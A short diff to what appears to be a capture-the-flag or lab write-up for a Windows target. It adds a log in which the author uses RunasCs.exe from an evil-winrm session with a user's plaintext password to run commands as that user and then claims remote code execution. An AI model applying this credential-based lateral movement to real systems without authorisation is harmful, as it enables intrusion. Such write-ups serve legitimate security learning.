@@ -770,9 +770,18 @@ evil-winrm-py PS C:\ProgramData>
 
 Ill upload it using my `m.kelly` session
 
-```pythom
+```python
+evil-winrm-py PS C:\ProgramData> .\RunasCs.exe c.sanches Password123! "cmd /c whoami"
+[*] Warning: The logon for user 'c.sanches' is limited. Use the flag combination --bypass-uac and --logon-type '8' to obtain a more privileged token.
 
+gearvault\c.sanches
+evil-winrm-py PS C:\ProgramData>
 ```
+
+And as seen here i can get RCE as `c.sanches`
+
+
+
 
 
 
